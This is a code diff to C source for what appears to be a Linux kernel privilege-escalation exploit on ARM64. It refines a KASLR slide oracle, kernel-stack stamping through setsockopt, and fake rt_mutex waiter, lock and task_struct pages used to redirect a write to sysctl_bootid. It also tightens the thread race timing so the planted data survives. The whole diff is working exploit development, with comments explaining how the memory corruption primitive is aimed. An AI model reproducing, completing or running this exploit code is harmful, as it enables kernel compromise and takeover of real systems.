@@ -84,6 +84,11 @@ static atomic_int slide_fire_k;
  * fires panicked from mid-copy torn reads — those panics carry no
  * information about the slide hypothesis under test). */
 static atomic_int slide_stamp_hold;
+/* Set by the stamper once it observes hold: the consumer waits for it so
+ * the freeze->fire gap is microseconds. The stamped region sits on the
+ * waiter's kernel stack and any EL0 IRQ entry frame lands there too; a 2ms
+ * gap (measured) loses the stamp in ~half the runs. */
+static atomic_int slide_stamp_halted;
 static char slide_stock_bootid[64];
 static int slide_stock_bootid_len;
 static uint64_t slide_slide;   /* per-boot KASLR slide (prefetch oracle) */
@@ -520,11 +525,20 @@ static void slide_stamp_build(int k) {
   uint64_t leak_p = SLIDE_READ_PAIR_IMAGE + sweep;
   uint64_t bootid_data = SLIDE_RANDOM_BOOT_ID_DATA_IMAGE + sweep;
   uint64_t mirror = SLIDE_MIRROR_LOCK_IMAGE + slide_slide;
+  /* The fake lock page becomes a live rbtree during the walk (step [7]
+   * enqueues the waiter into it). W2's *(P+8)=C and step [9]'s
+   * wake_up_process(waiter->task) must therefore NOT alias that page:
+   * with P == mirror, W2 lands on lock->waiters.rb_root.rb_node and the
+   * enqueue walks C as an rb_node; with task == mirror+8 the fake
+   * task_struct's state field aliases rb_leftmost. Three disjoint zeroed
+   * pages inside the same 5.1MB symbol-free .bss gap avoid both. */
+  uint64_t payload_p = SLIDE_MIRROR_LOCK_IMAGE + slide_slide - 0x200000ULL;
+  uint64_t task_page = SLIDE_MIRROR_LOCK_IMAGE + slide_slide + 0x200000ULL;
   /* waiter->task: the [9]-exit wake_up_process(W->task). The real
    * init_task is the right value only when the slide guess is right; on a
    * wrong guess it is a shifted .data word (runs 28: ttwu hang on its
    * pi_lock), so it is used only where a wrong guess is already fatal. */
-  uint64_t fake_task = mirror + 8;
+  uint64_t fake_task = task_page + 8;
 
   /* waiter field F lives at gsr + (STAMP_GSR_WAITER_OFF + F) */
   uint64_t *q = (uint64_t *)(slide_stamp_buf + slide_stamp_off);
@@ -551,10 +565,10 @@ static void slide_stamp_build(int k) {
    * directly (the UUID text shows the pointer), the "boot_id" procname stays
    * intact so a fresh lookup still works, and W2 lands in the mirror page. */
   if (getenv("GHOSTLOCK_PAYLOAD")) {
-    q[0] = mirror;                            /* P (readable, P+8 writable) */
+    q[0] = payload_p;                         /* P (readable, P+8 writable) */
     q[1] = 0;
     q[2] = SLIDE_SYSCTL_BOOTID_IMAGE + sweep; /* C = &sysctl_bootid */
-    q[3] = mirror;
+    q[3] = payload_p;
     q[4] = 0;
     q[5] = SLIDE_SYSCTL_BOOTID_IMAGE + sweep;
   }
@@ -649,9 +663,11 @@ static void slide_stamp_once(void) {
 /* spin without syscalls: the last planted copy stays resident on the
  * waiter's kernel stack until the next setsockopt overwrites it */
 static void slide_stamp_halt(void) {
+  atomic_store(&slide_stamp_halted, 1);
   while (atomic_load(&slide_stamp_hold)) {
     __asm__ volatile("yield" ::: "memory");
   }
+  atomic_store(&slide_stamp_halted, 0);
 }
 
 void *slide_consumer_thread(void *arg __attribute__((unused))) {
@@ -718,8 +734,15 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
       /* let the stamper re-plant with this fire's hypothesis, then
        * freeze the copy so the walk reads one consistent field set */
       usleep(10000);
+      atomic_store(&slide_stamp_halted, 0);
       atomic_store(&slide_stamp_hold, 1);
-      usleep(2000);
+      /* Do NOT sleep here: the stamped region is live kernel stack and an
+       * EL0 IRQ entry overwrites it. Wait only until the stamper has
+       * observed hold (it sets the flag after its last setsockopt
+       * returned), then fire immediately. */
+      for (int w = 0; w < 4000000 && !atomic_load(&slide_stamp_halted); w++) {
+        __asm__ volatile("yield" ::: "memory");
+      }
       int calls = atomic_load(&slide_consume_calls);
       atomic_store(&slide_consume_calls, calls + 1);
       errno = 0;
